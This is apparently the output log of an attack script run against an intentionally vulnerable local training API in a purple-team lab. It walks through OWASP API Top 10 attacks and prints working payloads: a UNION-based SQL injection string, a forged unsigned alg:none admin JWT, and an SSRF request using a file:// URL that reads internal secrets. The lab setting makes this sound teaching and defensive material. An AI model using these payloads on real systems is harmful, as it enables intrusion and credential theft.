@@ -1,0 +1,76 @@
+Target: http://127.0.0.1:8000
+
+========================================================================
+  ATTACK 1  |  API1:2023 BOLA / IDOR  |  Reading another user's account object
+========================================================================
+[*] Logged in as 'bob' (low-privileged user id 2).
+[*] Enumerating sequential object IDs /api/users/1..8 with bob's token...
+    GET /api/users/1 -> 200  username='alice' role='user' ssn='111-22-3333' card_last4='4321'
+    GET /api/users/2 -> 200
+    GET /api/users/3 -> 200  username='carol' role='user' ssn='333-44-5555' card_last4='5555'
+    GET /api/users/4 -> 200  username='admin' role='admin' ssn='999-99-9999' card_last4='0000'
+    GET /api/users/5 -> 404
+    GET /api/users/6 -> 404
+    GET /api/users/7 -> 404
+    GET /api/users/8 -> 404
+[*] bob received 3 full records belonging to other users.
+[+] EXPLOITED: BOLA: harvested 3 other users' records
+
+========================================================================
+  ATTACK 2  |  API3:2023 Excessive Data Exposure  |  Sensitive fields leaked in response
+========================================================================
+[*] GET /api/users/1 -> HTTP 200
+      password='Password123'  ssn='111-22-3333'
+[+] EXPLOITED: sensitive fields leaked: ['password', 'ssn', 'card_last4']
+
+========================================================================
+  ATTACK 3  |  API8:2023 Injection (SQLi)  |  UNION-based data exfiltration via ?search=
+========================================================================
+[*] Injected payload: x%' UNION SELECT id, username, password, 0 FROM users --
+[*] Server-side SQL: SELECT id,name,category,price FROM products WHERE name LIKE '%x%' UNION SELECT id, username, password, 0 FROM users --%'
+[*] HTTP 200, rows returned: 4
+      id=1 name='alice' category='Password123'
+      id=2 name='bob' category='bobby2024'
+      id=3 name='carol' category='qwerty'
+      id=4 name='admin' category='S3cureAdm!n'
+[+] EXPLOITED: credentials exfiltrated via the search field
+
+========================================================================
+  ATTACK 4  |  API2:2023 Broken Authentication  |  Forged JWT via alg:none -> privilege escalation
+========================================================================
+[*] Forged unsigned token claiming role=admin:
+      eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOjk5OSwidXNlcm5hbWUiOiJhdHRhY2tlciIsInJvbGUiOiJhZG1pbiJ9.
+[*] GET /api/admin/users with forged token -> HTTP 200
+       1 alice    user   balance=150.0
+       2 bob      user   balance=20.0
+       3 carol    user   balance=0.0
+       4 admin    admin  balance=99999.0
+[+] EXPLOITED: admin endpoint reached with an unsigned (alg:none) token
+
+========================================================================
+  ATTACK 5  |  API5:2023 Broken Function Level Auth  |  Low-priv user reaching admin function
+========================================================================
+[*] Signed a valid HS256 token with the guessed secret 'secret', role escalated to admin.
+[*] GET /api/admin/users -> HTTP 200
+[+] EXPLOITED: admin access via token signed with the guessed secret 'secret'
+
+========================================================================
+  ATTACK 6  |  API3:2023 Mass Assignment  |  Self-promotion to admin + balance tampering
+========================================================================
+[*] Logged in as 'carol' (user id 3, role=user, balance=0).
+[*] Sending PUT /api/users/3 with extra fields role=admin, balance=1000000 ...
+    HTTP 200, fields written: ['email', 'role', 'balance'], rejected: []
+    now: role='admin' balance=1000000.0
+[+] EXPLOITED: set privileged fields (role/balance) via mass assignment
+
+========================================================================
+  ATTACK 7  |  API7:2023 SSRF  |  Server coerced into reading an internal resource
+========================================================================
+[*] Asked the API to fetch: file:///home/claude/purple-api-lab/vulnerable-api/internal_secret.txt
+[*] GET /api/fetch -> HTTP 200
+      server response: 'INTERNAL-ONLY CONFIG\nAWS_SECRET_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\ndb_root_password=ShopFlow_Pr0d_2024\n'
+[+] EXPLOITED: server coerced into reading an internal resource
+
+========================================================================
+  Attack chain complete. Check shopflow_access.log for the blue-team view.
+========================================================================
